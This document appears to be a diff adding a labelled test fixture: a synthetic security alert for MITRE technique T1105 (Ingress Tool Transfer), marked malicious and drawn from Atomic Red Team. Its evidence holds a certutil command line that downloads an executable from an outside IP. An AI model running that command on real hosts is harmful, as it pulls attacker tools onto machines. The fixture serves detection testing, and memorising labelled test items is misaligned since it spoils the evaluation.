@@ -1,0 +1,48 @@
+{
+  "class_uid": 2004,
+  "alert_id": "al-T1105",
+  "tenant_id": "integrity",
+  "time": "2026-09-01T14:00:00Z",
+  "severity_id": 4,
+  "title": "Ingress Tool Transfer (T1105)",
+  "rule_id": "rule-T1105",
+  "rule_name": "Ingress Tool Transfer (T1105)",
+  "source": "elastic",
+  "attacks": [
+    {
+      "technique_id": "T1105",
+      "technique_name": "Ingress Tool Transfer",
+      "tactic": "command-and-control"
+    }
+  ],
+  "host": "wks-031",
+  "user": "bwayne",
+  "evidences": [
+    {
+      "kind": "process",
+      "data": {
+        "process": {
+          "command_line": "certutil.exe -urlcache -split -f http://203.0.113.7/x.exe",
+          "name": "certutil.exe",
+          "hash": {
+            "sha256": "f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6"
+          }
+        },
+        "destination": {
+          "ip": "203.0.113.7"
+        }
+      }
+    }
+  ],
+  "raw": {
+    "context": {
+      "change_ticket": null
+    },
+    "kibana.alert.rule.uuid": "rule-T1105"
+  },
+  "label": {
+    "ground_truth": "malicious",
+    "technique_id": "T1105",
+    "source": "atomic-red-team:Ingress Tool Transfer"
+  }
+}
